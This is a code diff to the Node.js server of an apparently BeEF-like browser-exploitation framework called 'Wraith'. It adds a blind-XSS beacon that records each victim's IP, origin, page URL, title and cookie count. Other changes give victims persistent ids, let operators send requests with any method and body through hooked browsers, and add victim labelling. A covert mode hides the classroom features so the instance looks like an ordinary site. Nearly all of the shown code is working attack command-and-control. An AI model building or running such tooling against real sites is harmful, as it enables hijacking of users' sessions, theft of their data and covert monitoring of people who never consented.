@@ -105,6 +105,28 @@ app.get('/hook.js', (_req, res) => {
   res.sendFile(path.join(PUBLIC, 'hook.js'));
 });
 
+// Blind-XSS beacon: the hook fires this one-shot <img> GET the instant it
+// loads, before any WebSocket. If the victim's network blocks WS, this is
+// still proof the payload fired — and it answers "where did it fire?" with
+// origin/URL/title over the most-permitted request a browser makes.
+app.get('/beacon', (req, res) => {
+  res.set('Cache-Control', 'no-store');
+  if (!config.beacon) return res.status(204).end();
+  const q = req.query || {};
+  const id = typeof q.id === 'string' && /^[0-9a-f]{8}$/.test(q.id)
+    ? q.id : crypto.randomUUID().slice(0, 8);
+  const isNew = store.beacon(id, {
+    ip: clientIp(req),
+    ua: typeof q.a === 'string' ? q.a.slice(0, 300) : '',
+    origin: typeof q.o === 'string' ? q.o.slice(0, 300) : '',
+    page: typeof q.u === 'string' ? q.u.slice(0, 300) : '',
+    title: typeof q.t === 'string' ? q.t.slice(0, 300) : '',
+    cookies: q.c ? (parseInt(q.c, 10) || 0) : undefined
+  }, Date.now());
+  if (isNew) emitEvent('hook', `Beacon fired from ${q.o || '?'} — payload executed (no WebSocket yet)`, id);
+  res.status(204).end();
+});
+
 // Classroom extras. In covert mode (WRAITH_COVERT=1) the instance should read
 // like an ordinary small site, so the demo victim page and the deliberately
 // vulnerable lab are not mounted at all.
@@ -201,7 +223,7 @@ const server = http.createServer(app);
 // ---- WebSocket layer ----------------------------------------------------
 // Two separate WSS instances (noServer) multiplexed onto one HTTP server,
 // picked by the upgrade request path.
-const hookWss = new WebSocketServer({ noServer: true });
+const hookWss = new WebSocketServer({ noServer: true, maxPayload: 25 * 1024 * 1024 });
 const opWss = new WebSocketServer({ noServer: true });
 
 server.on('upgrade', (req, socket, head) => {
@@ -210,8 +232,20 @@ server.on('upgrade', (req, socket, head) => {
     hookWss.handleUpgrade(req, socket, head, ws => hookWss.emit('connection', ws, req));
   } else if (pathname === '/ws/operator') {
     // Browser operators authenticate via the session cookie (sent on the
-    // upgrade). Scripted operators may pass ?key=<password> instead.
-    const keyParam = searchParams.get('key');
+    // upgrade). Scripted operators pass the key in the
+    // Sec-WebSocket-Protocol header as "wraith-key, <password>" — the
+    // preferred channel, because headers never land in the nginx access log
+    // (the request line does). ?key=<password> still works for compat but
+    // DOES appear in the access log.
+    const protoMatch = String(req.headers['sec-websocket-protocol'] || '')
+      .match(/^wraith-key,(.+)$/);
+    let keyParam = searchParams.get('key');
+    if (protoMatch) {
+      // encodeURIComponent on the client keeps any password a single valid
+      // subprotocol token (RFC 6455 subprotocols can't hold spaces/commas).
+      try { keyParam = decodeURIComponent(protoMatch[1].trim()); }
+      catch { keyParam = protoMatch[1].trim(); }
+    }
     const keyOk = config.operatorPassword && keyParam && passwordOk(keyParam);
     if (!isAuthed(req) && !keyOk) {
       socket.write('HTTP/1.1 401 Unauthorized\r\n\r\n');
@@ -272,7 +306,14 @@ hookWss.on('connection', (ws, req) => {
     let msg; try { msg = JSON.parse(raw); } catch { return; }
 
     if (msg.type === 'register') {
-      const id = crypto.randomUUID().slice(0, 8);
+      // Stable identity: the hook proposes its persisted id (BeEF's beefid,
+      // via localStorage). Reuse it unless another LIVE socket holds it —
+      // two tabs sharing one storage id each get their own card.
+      let id = crypto.randomUUID().slice(0, 8);
+      if (typeof msg.id === 'string' && /^[0-9a-f]{8}$/.test(msg.id)) {
+        const live = victims.get(msg.id);
+        if (store.get(msg.id) && !(live && live.online)) id = msg.id;
+      }
       const now = Date.now();
       const fp = sanitizeFp(msg.fp || {});
       fp.ip = clientIp(req); // trust the socket, not the client, for IP
@@ -334,6 +375,12 @@ hookWss.on('connection', (ws, req) => {
       toOperators({ type: 'mirror-page', victimId: victim.id, reqId: msg.reqId,
                     url: page.url, finalUrl: page.finalUrl, status: page.status,
                     html: page.html, error: page.error, at });
+    } else if (msg.type === 'page') {
+      // SPA navigation: URL changed without a reload — refresh where-it-fired.
+      victim.fp.page = String(msg.href || '').slice(0, 300);
+      if (msg.title != null) victim.fp.title = String(msg.title).slice(0, 300);
+      store.pageUpdate(victim.id, victim.fp.page, victim.fp.title);
+      pushRoster();
     }
   });
 
@@ -394,7 +441,9 @@ opWss.on('connection', ws => {
       pushRoster();
     } else if ((msg.type === 'mirror-dom' || msg.type === 'mirror-fetch') && v && v.online) {
       // Relay a mirror request to the victim (live DOM, or fetch a same-origin URL).
-      send(v.ws, { type: msg.type, reqId: msg.reqId, url: msg.url });
+      send(v.ws, { type: msg.type, reqId: msg.reqId, url: msg.url,
+                   method: typeof msg.method === 'string' ? msg.method.slice(0, 10) : 'GET',
+                   body: typeof msg.body === 'string' ? msg.body.slice(0, 100000) : '' });
     } else if (msg.type === 'hide' && msg.victimId) {
       // Remove the card from the console but KEEP everything on disk.
       store.setHidden(msg.victimId, true);
@@ -407,6 +456,10 @@ opWss.on('connection', ws => {
         store.remove(msg.victimId);
         pushRoster();
       }
+    } else if (msg.type === 'label' && msg.victimId) {
+      // Operator-assigned name (double-click a victim card in the console).
+      store.setLabel(msg.victimId, typeof msg.label === 'string' ? msg.label.slice(0, 60) : null);
+      pushRoster();
     }
   });
 
